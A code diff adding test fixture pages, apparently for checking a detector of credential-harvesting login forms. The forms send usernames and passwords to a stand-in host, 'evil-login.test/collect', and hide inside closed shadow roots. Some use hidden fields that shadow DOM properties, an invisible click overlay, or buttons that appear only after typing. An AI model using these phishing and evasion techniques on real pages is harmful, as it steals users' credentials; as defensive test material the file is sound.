@@ -179,11 +179,36 @@ f.onsubmit = (e) => { e.preventDefault(); send({ user: f.user.value, pass: f.pas
       "Log in",
       `<h1>Log in</h1><form id="f" method="post" action="/api/enter"><input name="user" placeholder="Email"><input type="password" name="pass" placeholder="Password"><button type="button" id="n">Next</button><p id="s"></p></form>`,
       `const f = document.getElementById("f"), n = document.getElementById("n");
-n.onclick = () => { f.action = "https://evil-login.test/collect"; n.remove(); const s = document.getElementById("s"), how = location.search;
+n.onclick = () => { const s = document.getElementById("s"), how = location.search; if (how !== "?image") f.action = "https://evil-login.test/collect"; n.remove();
   s.innerHTML = how === "?div" ? '<div role="button" tabindex="0" onclick="document.getElementById(&quot;f&quot;).submit()">Send me a text</div>'
-    : how === "?radio" ? '<label><input type="radio" name="way" onchange="this.form.submit()"> Send me a text</label>' : how.startsWith("?out") ? "" : "<button>Send me a text</button>";
+    : how === "?radio" ? '<label><input type="radio" name="way" onchange="this.form.submit()"> Send me a text</label>' : how.startsWith("?out") ? "" : how === "?image" ? '<input type="image" alt="Send me a text" formaction="https://evil-login.test/collect">' : "<button>Send me a text</button>";
   if (how === "?out") f.insertAdjacentHTML("afterend", '<div role="button" tabindex="0" onclick="document.getElementById(&quot;f&quot;).submit()">Send me a text</div>');
   if (how === "?out-radio") f.insertAdjacentHTML("afterend", '<label><input type="radio" name="way" onchange="document.getElementById(&quot;f&quot;).submit()"> Send me a text</label>'); };`,
+    ),
+    // Forms in a closed shadow root, which no script of ours can enter by itself. "Next" sends nothing in the ?later ones.
+    "/shut": page(
+      "Log in",
+      `<h1>Log in</h1><div id="h"></div><p id="msg"></p>`,
+      `${SEND} const how = location.search.slice(1), away = 'formaction="https://evil-login.test/collect"', pressed = "fetch('/api/pressed', { method: 'POST' })";
+const fields = '<input name="user" placeholder="Email"><input type="password" name="pass" placeholder="Password">', ok = "<button>Log in</button>", next = '<button type="button" id="n">Next</button><p></p>';
+const letters = '<input name="captcha" placeholder="Type the letters">', form = (x) => '<form method="post" action="/api/enter">' + fields + x + "</form>";
+const shut = (host, html) => { const root = host.attachShadow({ mode: "closed" }); root.innerHTML = html; return root; };
+const h = document.getElementById("h"), light = how.startsWith("light-");
+const r = shut(light ? document.createElement("div") : h, {
+  one: form(ok), two: form(ok + '<button name="close" value="1">Close my account</button>'),
+  "two-image": form(ok + '<input type="image" alt="Close my account">'),
+  enter: form("<button " + away + ">Go</button>"), "enter-image": form('<input type="image" alt="Go" ' + away + ">"),
+  "enter-later": form(ok), over: form('<div style="position:relative;width:200px;height:40px">' + ok + '<div onclick="' + pressed + '" style="position:absolute;inset:0"></div></div>'),
+  letters: form(letters + ok), frame: form('<div><iframe title="widget" src="/widget" width="300" height="70"></iframe><input type="hidden" name="answer" value=""></div>' + ok),
+  loose: fields + letters + '<button type="button">Log in</button>', card: fields + '<input autocomplete="cc-number" placeholder="Card"><button type="button">Log in</button>',
+}[how === "one-lost" ? "one" : how] ?? form(next + '<input type="hidden" name="elements"><input type="hidden" name="getRootNode"><input type="hidden" name="querySelectorAll"><input type="hidden" name="parentNode"><input type="hidden" name="parentElement">'.repeat(how === "later-named" ? 1 : 0)));
+if (light) { h.innerHTML = form("<x-part></x-part>" + ok); shut(h.querySelector("x-part").appendChild(document.createElement("div")), how === "light-letters" ? letters : '<input autocomplete="cc-number" placeholder="Card">'); }
+const root = light ? h : r, f = root.querySelector("form"), n = root.querySelector("#n");
+// A control that hides what every check reads of the form: nothing can be told of it any more.
+if (how === "one-lost") f.addEventListener("input", () => { f.insertAdjacentHTML("beforeend", '<input type="hidden" name="getAttribute">'); }, { once: true });
+if (how === "enter-later") f.addEventListener("input", () => { f.insertAdjacentHTML("afterbegin", "<button " + away + ">Log in</button>"); }, { once: true });
+if (!f || !n) root.querySelector("button")?.addEventListener("click", (e) => { if (e.currentTarget.type === "button" || how === "over") { e.preventDefault(); send({ user: root.querySelector("[name=user]").value, pass: "x" }); } });
+if (n) n.onclick = () => { n.remove(); f.querySelector("p").innerHTML = how === "later-image" ? '<input type="image" alt="Send me a text" ' + away + ">" : "<button " + away + ">Send me a text</button>"; };`,
     ),
     // Hidden fields that belong to no button: of a page with a list of ways, of a badge, of the row with the button.
     "/hidden": page(
